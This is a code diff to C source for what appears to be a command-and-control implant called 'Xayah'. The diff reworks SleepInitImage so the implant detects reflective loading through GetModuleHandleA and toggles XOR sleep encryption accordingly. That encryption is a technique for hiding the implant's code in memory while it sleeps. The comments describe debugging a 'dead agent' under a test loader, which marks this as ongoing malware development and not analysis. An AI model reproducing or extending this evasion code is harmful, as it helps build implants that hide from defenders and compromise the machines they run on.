@@ -164,9 +164,32 @@ XAYAH VOID XayahSleep( DWORD Milliseconds )
 XAYAH VOID SleepInitImage( VOID )
 {
     NAMESPACE_XAYAH
-    LocateImage( &Instance->Session.BaseMemory, &Instance->Session.BaseSize );
+    PVOID  hostMod = NULL;
+    PVOID  imgBeg  = NULL;
+    SIZE_T imgSz   = 0;
+
+    LocateImage( &imgBeg, &imgSz );
+
+    /*
+     * XOR sleep encrypts [Start..ENDOFCODE]. Safe when that range is a real
+     * mapping. Under testloader / VirtualAlloc the range can disagree with
+     * host modules and we fault inside SleepWorker while the loader EXE keeps
+     * running (looks like a "dead" agent). Use plain NtDelay in that case.
+     */
+    if ( imgSz && Instance->Win32.GetModuleHandleA )
+        hostMod = Instance->Win32.GetModuleHandleA( NULL );
+
+    if ( imgBeg && imgSz && hostMod && (PVOID)imgBeg != hostMod ) {
+        Instance->Session.BaseMemory = imgBeg;
+        Instance->Session.BaseSize   = 0;
+        XDBG( "SleepInitImage: reflective load -> XOR sleep off" );
+        return;
+    }
+
+    Instance->Session.BaseMemory = imgBeg;
+    Instance->Session.BaseSize   = imgSz;
     if ( Instance->Session.BaseSize )
-        XDBG( "SleepInitImage: base located" );
+        XDBG( "SleepInitImage: base located (XOR sleep on)" );
     else
         XDBG( "SleepInitImage: locate failed: sleep XOR disabled" );
 }
